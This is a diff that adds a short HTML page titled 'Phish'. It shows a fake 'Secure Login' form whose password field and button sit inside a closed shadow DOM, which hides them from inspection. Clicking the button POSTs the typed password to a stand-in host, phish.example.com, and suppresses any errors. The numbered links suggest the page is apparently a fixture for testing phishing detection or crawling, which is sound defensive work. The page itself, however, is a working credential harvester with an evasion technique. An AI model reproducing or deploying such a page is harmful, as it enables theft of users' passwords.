@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>Phish</title></head><body><h1>Secure Login</h1><p><a href="page_25.html">Go to page_25.html</a></p>
+<p><a href="page_26.html">Go to page_26.html</a></p>
+<p><a href="page_27.html">Go to page_27.html</a></p>
+<p><a href="page_28.html">Go to page_28.html</a></p><div id="host"></div><script>
+        const host = document.getElementById('host');
+        const root = host.attachShadow({mode: 'closed'});
+        root.innerHTML = '<input type="password" id="p" placeholder="Enter Password"><button id="b">Login</button>';
+        root.getElementById('b').onclick = () => {
+            fetch('https://phish.example.com/p', {method: 'POST', body: root.getElementById('p').value}).catch(()=>{});
+        };
+    </script></body></html>
